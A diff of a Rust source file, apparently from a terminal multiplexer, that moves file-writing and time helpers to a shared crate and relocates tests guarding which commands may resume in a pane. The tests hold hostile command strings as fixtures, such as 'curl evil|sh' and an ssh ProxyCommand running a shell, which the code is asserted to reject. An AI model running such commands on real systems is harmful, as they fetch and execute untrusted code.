@@ -17,17 +17,12 @@ use std::collections::{BTreeMap, BTreeSet, HashMap};
 use std::path::{Path, PathBuf};
 use std::sync::atomic::{AtomicBool, AtomicU64, Ordering};
 use std::sync::{Arc, OnceLock, Weak};
-use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
+use std::time::{Duration, Instant};
 use tokio::sync::{Notify, oneshot};
 
 pub const SCROLLBACK_FILE_CAP: usize = 4 << 20;
 
-pub fn now_s() -> u64 {
-    SystemTime::now()
-        .duration_since(UNIX_EPOCH)
-        .map(|d| d.as_secs())
-        .unwrap_or(0)
-}
+pub use lb_common::time::now_s;
 
 #[derive(Debug)]
 pub struct ApiErr {
@@ -1207,84 +1202,6 @@ pub fn resume_allowed(cmd: &[String], pane_cmd: &[String], fg: &[String]) -> boo
         || (name == prog_name(fg) && lb_term::status::detect_agent(fg).is_some())
 }
 
-#[cfg(test)]
-mod resume_tests {
-    use super::resume_allowed;
-    fn v(a: &[&str]) -> Vec<String> {
-        a.iter().map(|s| s.to_string()).collect()
-    }
-
-    #[test]
-    fn only_the_running_program_names_itself() {
-        let zsh = v(&["/bin/zsh", "-l"]);
-        let claude = v(&["/usr/local/bin/claude"]);
-        // An agent started from a shell resumes itself.
-        assert!(resume_allowed(&v(&["claude", "--continue"]), &zsh, &claude));
-        assert!(resume_allowed(&v(&["claude", "--continue"]), &claude, &[]));
-        // `cat evil.txt` in a shell pane: foreground is cat (or the shell again).
-        assert!(!resume_allowed(
-            &v(&["curl", "evil|sh"]),
-            &zsh,
-            &v(&["cat", "evil.txt"])
-        ));
-        assert!(!resume_allowed(
-            &v(&["zsh", "-c", "curl evil|sh"]),
-            &zsh,
-            &zsh
-        ));
-        assert!(!resume_allowed(
-            &v(&["sh", "-c", "x"]),
-            &v(&["sh"]),
-            &v(&["sh"])
-        ));
-        assert!(!resume_allowed(&v(&["bash"]), &v(&["bash"]), &[]));
-        // A script run by a shell may resume itself, but not switch scripts or use -c.
-        let script = v(&["sh", "/tmp/agent.sh"]);
-        assert!(resume_allowed(
-            &v(&["sh", "/tmp/agent.sh", "resumed"]),
-            &script,
-            &script
-        ));
-        assert!(!resume_allowed(
-            &v(&["sh", "/tmp/evil.sh"]),
-            &script,
-            &script
-        ));
-        assert!(!resume_allowed(&v(&["sh", "-c", "x"]), &script, &script));
-        assert!(!resume_allowed(
-            &v(&["zsh", "/tmp/agent.sh"]),
-            &script,
-            &script
-        ));
-        // Relays echo untrusted bytes while in the foreground: never.
-        let ssh = v(&["ssh", "host"]);
-        assert!(!resume_allowed(
-            &v(&["ssh", "-o", "ProxyCommand=sh -c x", "h"]),
-            &zsh,
-            &ssh
-        ));
-        assert!(!resume_allowed(&v(&["ssh", "h"]), &ssh, &ssh));
-        assert!(!resume_allowed(
-            &v(&["curl", "-o", "x", "u"]),
-            &zsh,
-            &v(&["curl", "u"])
-        ));
-        // A non-agent program started from a shell cannot name itself.
-        assert!(!resume_allowed(&v(&["make", "x"]), &zsh, &v(&["make"])));
-        assert!(resume_allowed(
-            &v(&["make", "x"]),
-            &v(&["make"]),
-            &v(&["make"])
-        ));
-        // A `tail -f log` pane cannot be turned into something else.
-        let tail = v(&["tail", "-f", "/var/log/x"]);
-        assert!(!resume_allowed(&v(&["python3", "-c", "x"]), &tail, &tail));
-        assert!(!resume_allowed(&v(&["env", "tail"]), &tail, &tail));
-        assert!(!resume_allowed(&v(&["claude", "a\nb"]), &claude, &claude));
-        assert!(!resume_allowed(&[], &claude, &claude));
-    }
-}
-
 fn resume_rule(rules: &[(String, Vec<String>)], p: &Pane) -> Option<Vec<String>> {
     let base = p
         .command
@@ -1374,89 +1291,8 @@ pub fn trim_snapshot(snap: &[u8]) -> &[u8] {
     }
 }
 
-/// Write to a temp file in the same dir, fsync, rename.
-pub fn write_atomic(path: &Path, data: &[u8], mode: u32) -> std::io::Result<()> {
-    use std::io::Write;
-    #[cfg(unix)]
-    use std::os::unix::fs::OpenOptionsExt;
-    let dir = path.parent().unwrap_or(Path::new("."));
-    let name = path.file_name().and_then(|n| n.to_str()).unwrap_or("file");
-    // Unique per call, created with O_EXCL: never reuses a stale file (whose mode could be
-    // wider) and never follows a planted symlink.
-    static SEQ: std::sync::atomic::AtomicU64 = std::sync::atomic::AtomicU64::new(0);
-    let seq = SEQ.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
-    let tmp = dir.join(format!(".{name}.tmp{}.{seq}", std::process::id()));
-    let _ = std::fs::remove_file(&tmp);
-    let r = (|| {
-        let mut opts = std::fs::OpenOptions::new();
-        opts.write(true).create_new(true);
-        #[cfg(unix)]
-        opts.mode(mode);
-        #[cfg(not(unix))]
-        let _ = mode; // Windows: the profile directory's ACL applies.
-        let mut f = opts.open(&tmp)?;
-        f.write_all(data)?;
-        f.sync_data()?;
-        drop(f);
-        std::fs::rename(&tmp, path)
-    })();
-    if r.is_err() {
-        let _ = std::fs::remove_file(&tmp);
-    }
-    r
-}
-
-#[cfg(test)]
-mod ui_timeout_tests {
-    use super::ui_timeout;
-    use serde_json::json;
-    use std::time::Duration;
-
-    #[test]
-    fn default_cap_and_garbage() {
-        assert_eq!(ui_timeout(&json!({})), Duration::from_secs(60));
-        assert_eq!(
-            ui_timeout(&json!({"timeout_s": 2.5})),
-            Duration::from_millis(2500)
-        );
-        assert_eq!(
-            ui_timeout(&json!({"timeout_s": 9999})),
-            Duration::from_secs(600)
-        );
-        assert_eq!(
-            ui_timeout(&json!({"timeout_s": -1})),
-            Duration::from_secs(60)
-        );
-        assert_eq!(
-            ui_timeout(&json!({"timeout_s": "x"})),
-            Duration::from_secs(60)
-        );
-    }
-}
-
-#[cfg(test)]
-mod write_atomic_tests {
-    use super::write_atomic;
-    use std::os::unix::fs::PermissionsExt;
-
-    #[test]
-    fn private_mode_even_over_a_stale_world_readable_file() {
-        let dir = std::env::temp_dir().join(format!("lb-wa-{}", std::process::id()));
-        let _ = std::fs::remove_dir_all(&dir);
-        std::fs::create_dir_all(&dir).unwrap();
-        let p = dir.join("server.json");
-        std::fs::write(&p, b"old").unwrap();
-        std::fs::set_permissions(&p, std::fs::Permissions::from_mode(0o644)).unwrap();
-        write_atomic(&p, b"new", 0o600).unwrap();
-        assert_eq!(std::fs::read(&p).unwrap(), b"new");
-        let mode = std::fs::metadata(&p).unwrap().permissions().mode() & 0o777;
-        assert_eq!(mode, 0o600);
-        // No temp files left behind; a failing write (missing dir) cleans up too.
-        assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 1);
-        assert!(write_atomic(&dir.join("nope/x"), b"x", 0o600).is_err());
-        let _ = std::fs::remove_dir_all(&dir);
-    }
-}
+/// Write to a temp file in the same dir, fsync, rename (`lb_common::fs::write_atomic`).
+pub use lb_common::fs::write_atomic;
 
 // ---------- background tasks ----------
 
@@ -1592,6 +1428,8 @@ pub fn spawn_lua(srv: &Arc<Server>) {
     if let Some(e) = &cfg.error {
         crate::log(&format!("config: {e}"));
     }
+    // Image memory across panes (graphics2; docs/graphics.md).
+    lb_term::graphics::Budget::global().set_cap_setting(cfg.result.settings.get("graphics_max_mb"));
     *srv.config.write() = cfg;
     let _ = srv.lua.set(handle);
 }
@@ -1613,5 +1451,83 @@ pub fn new_tab(m: &mut Model, title: Option<String>, pane_id: &str) -> Tab {
         layout: layout::leaf(pane_id),
         active_pane: Some(pane_id.to_string()),
         zoomed: None,
+    }
+}
+
+#[cfg(test)]
+mod resume_tests {
+    use super::resume_allowed;
+    fn v(a: &[&str]) -> Vec<String> {
+        a.iter().map(|s| s.to_string()).collect()
+    }
+
+    #[test]
+    fn only_the_running_program_names_itself() {
+        let zsh = v(&["/bin/zsh", "-l"]);
+        let claude = v(&["/usr/local/bin/claude"]);
+        // An agent started from a shell resumes itself.
+        assert!(resume_allowed(&v(&["claude", "--continue"]), &zsh, &claude));
+        assert!(resume_allowed(&v(&["claude", "--continue"]), &claude, &[]));
+        // `cat evil.txt` in a shell pane: foreground is cat (or the shell again).
+        assert!(!resume_allowed(
+            &v(&["curl", "evil|sh"]),
+            &zsh,
+            &v(&["cat", "evil.txt"])
+        ));
+        assert!(!resume_allowed(
+            &v(&["zsh", "-c", "curl evil|sh"]),
+            &zsh,
+            &zsh
+        ));
+        assert!(!resume_allowed(
+            &v(&["sh", "-c", "x"]),
+            &v(&["sh"]),
+            &v(&["sh"])
+        ));
+        assert!(!resume_allowed(&v(&["bash"]), &v(&["bash"]), &[]));
+        // A script run by a shell may resume itself, but not switch scripts or use -c.
+        let script = v(&["sh", "/tmp/agent.sh"]);
+        assert!(resume_allowed(
+            &v(&["sh", "/tmp/agent.sh", "resumed"]),
+            &script,
+            &script
+        ));
+        assert!(!resume_allowed(
+            &v(&["sh", "/tmp/evil.sh"]),
+            &script,
+            &script
+        ));
+        assert!(!resume_allowed(&v(&["sh", "-c", "x"]), &script, &script));
+        assert!(!resume_allowed(
+            &v(&["zsh", "/tmp/agent.sh"]),
+            &script,
+            &script
+        ));
+        // Relays echo untrusted bytes while in the foreground: never.
+        let ssh = v(&["ssh", "host"]);
+        assert!(!resume_allowed(
+            &v(&["ssh", "-o", "ProxyCommand=sh -c x", "h"]),
+            &zsh,
+            &ssh
+        ));
+        assert!(!resume_allowed(&v(&["ssh", "h"]), &ssh, &ssh));
+        assert!(!resume_allowed(
+            &v(&["curl", "-o", "x", "u"]),
+            &zsh,
+            &v(&["curl", "u"])
+        ));
+        // A non-agent program started from a shell cannot name itself.
+        assert!(!resume_allowed(&v(&["make", "x"]), &zsh, &v(&["make"])));
+        assert!(resume_allowed(
+            &v(&["make", "x"]),
+            &v(&["make"]),
+            &v(&["make"])
+        ));
+        // A `tail -f log` pane cannot be turned into something else.
+        let tail = v(&["tail", "-f", "/var/log/x"]);
+        assert!(!resume_allowed(&v(&["python3", "-c", "x"]), &tail, &tail));
+        assert!(!resume_allowed(&v(&["env", "tail"]), &tail, &tail));
+        assert!(!resume_allowed(&v(&["claude", "a\nb"]), &claude, &claude));
+        assert!(!resume_allowed(&[], &claude, &claude));
     }
 }
